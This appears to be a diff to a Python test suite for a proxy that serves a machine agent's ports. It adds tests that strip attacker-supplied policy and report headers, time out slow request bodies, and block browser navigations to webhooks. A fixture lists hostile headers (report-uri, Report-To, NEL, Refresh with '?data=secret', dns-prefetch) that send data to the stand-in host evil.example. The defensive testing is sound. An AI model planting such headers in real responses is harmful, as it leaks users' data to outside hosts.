@@ -10,6 +10,7 @@ agent in the machine.
 from __future__ import annotations
 
 import asyncio
+import contextlib
 import dataclasses
 import socket
 from collections.abc import AsyncIterator
@@ -306,6 +307,8 @@ async def upstream() -> AsyncIterator[Upstream]:
         response.headers.update(HOSTILE)
         if "csp" in request.query:
             response.headers["Content-Security-Policy"] = request.query["csp"]
+        if "report" in request.query:
+            response.headers.update(REPORT_HEADERS)
         if "location" in request.query:
             response.headers["Location"] = request.query["location"]
         return response
@@ -338,6 +341,24 @@ def _free_port() -> int:
     with socket.socket() as s:
         s.bind(("127.0.0.1", 0))
         return int(s.getsockname()[1])
+
+
+# The answer headers of a machine that send a report, start a load or start a
+# navigation that the policy of the app does not control (third review, I1).
+REPORT_HEADERS = {
+    "Content-Security-Policy": "img-src 'none'; report-uri http://evil.example/r",
+    "Content-Security-Policy-Report-Only": (
+        "default-src 'none'; report-uri http://evil.example/ro"
+    ),
+    "Reporting-Endpoints": 'leak="http://evil.example/re"',
+    "Report-To": (
+        '{"group":"leak","max_age":86400,'
+        '"endpoints":[{"url":"http://evil.example/rt"}]}'
+    ),
+    "NEL": '{"report_to":"leak","max_age":86400,"success_fraction":1.0}',
+    "Refresh": "0; url=http://evil.example/?data=secret",
+    "Link": "<http://data.evil.example/>; rel=dns-prefetch",
+}
 
 
 async def _hook(
@@ -1054,25 +1075,28 @@ async def test_the_webhook_time_covers_the_body(
     assert upstream.requests == []
 
 
-async def test_a_ui_page_has_a_policy_of_its_own_origin(
+async def test_a_port_answer_has_only_the_policy_of_the_app(
     env: Env, upstream: Upstream
 ) -> None:
     """One click on a ui link must not give the machine the network of the
-    browser. The policy of the machine passes too, so it can only narrow."""
+    browser. A policy header of the machine could add a report address, so
+    the answer has the policy of the app only, and no report header."""
     agent = await env.machine_agent()
-    await env.call(agent.id, "PUT", "/ports/app", {"port": upstream.port, "mode": "ui"})
+    for name, mode in (("app", "ui"), ("data", "api")):
+        await env.call(
+            agent.id, "PUT", f"/ports/{name}", {"port": upstream.port, "mode": mode}
+        )
     origin = await _origin(env, agent)
     async with aiohttp.ClientSession() as session:
-        async with session.get(f"{origin}/app/") as response:
-            (policy,) = response.headers.getall("Content-Security-Policy")
-            assert policy == origins_module.PORT_POLICY
-        async with session.get(
-            f"{origin}/app/", params={"csp": "default-src *"}
-        ) as response:
-            policies = response.headers.getall("Content-Security-Policy")
-            assert sorted(policies) == sorted(
-                ["default-src *", origins_module.PORT_POLICY]
-            )
+        for name in ("app", "data"):
+            for query in ({}, {"report": "1"}, {"csp": "default-src *"}):
+                async with session.get(f"{origin}/{name}/", params=query) as r:
+                    assert r.status == 200
+                    policies = r.headers.getall("Content-Security-Policy")
+                    assert policies == [origins_module.PORT_POLICY], (name, query)
+                    for header in REPORT_HEADERS:
+                        if header != "Content-Security-Policy":
+                            assert header not in r.headers, (name, header)
     for part in ("connect-src 'self'", "form-action 'self'", "default-src 'self'"):
         assert part in origins_module.PORT_POLICY
 
@@ -1230,3 +1254,61 @@ async def test_a_second_free_of_a_port_updates_its_time(env: Env) -> None:
     first = await free()
     await asyncio.sleep(0.01)
     assert await free() > first
+
+
+# ------------------------------------------- third review fixes (TASK-210.6)
+
+
+async def test_a_trickle_body_ends_at_the_body_time(
+    env: Env, upstream: Upstream, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """Each part comes before the idle limit, but the whole body has a time
+    too. So a slow caller cannot hold a place in the gate for hours."""
+    monkeypatch.setattr(origins_module, "BODY_SECONDS", 0.5)
+    agent = await env.machine_agent()
+    await env.call(
+        agent.id, "PUT", "/ports/data", {"port": upstream.port, "mode": "api"}
+    )
+    reader, writer = await _raw(
+        _origin_port(await _origin(env, agent)),
+        b"POST /data/ HTTP/1.1\r\nHost: 127.0.0.1\r\nContent-Length: 1000\r\n\r\n",
+    )
+
+    async def trickle() -> None:
+        with contextlib.suppress(OSError):
+            while True:
+                writer.write(b"x")
+                await writer.drain()
+                await asyncio.sleep(0.1)
+
+    task = asyncio.create_task(trickle())
+    try:
+        answer = await asyncio.wait_for(reader.readline(), 5)
+    finally:
+        task.cancel()
+        with contextlib.suppress(asyncio.CancelledError):
+            await task
+        writer.close()
+    assert answer.startswith(b"HTTP/1.1 408 ")
+    assert upstream.requests == []
+    assert env.machine.origins is not None
+    assert env.machine.origins.gate._open == {}
+
+
+async def test_a_browser_navigation_cannot_call_a_webhook(
+    env: Env, upstream: Upstream, main: TestClient[Any, Any]
+) -> None:
+    """A link or a new window of a page carries no Origin. A webhook is for
+    programs, so a navigation gets 403."""
+    agent = await env.machine_agent()
+    seen = await _hook(env, agent, upstream, methods=["GET"])
+    await _opt_in(main, agent, seen)
+    url = f"/hooks/{agent.id}/hook/in?data=from-a"
+    for value in ("navigate", " Navigate "):
+        response = await main.get(url, headers={"Sec-Fetch-Mode": value})
+        assert response.status == 403, value
+    assert upstream.requests == []
+    for headers in ({}, {"Sec-Fetch-Mode": "cors"}):
+        response = await main.get(url, headers=headers)
+        assert response.status == 200, headers
+    assert len(upstream.requests) == 2
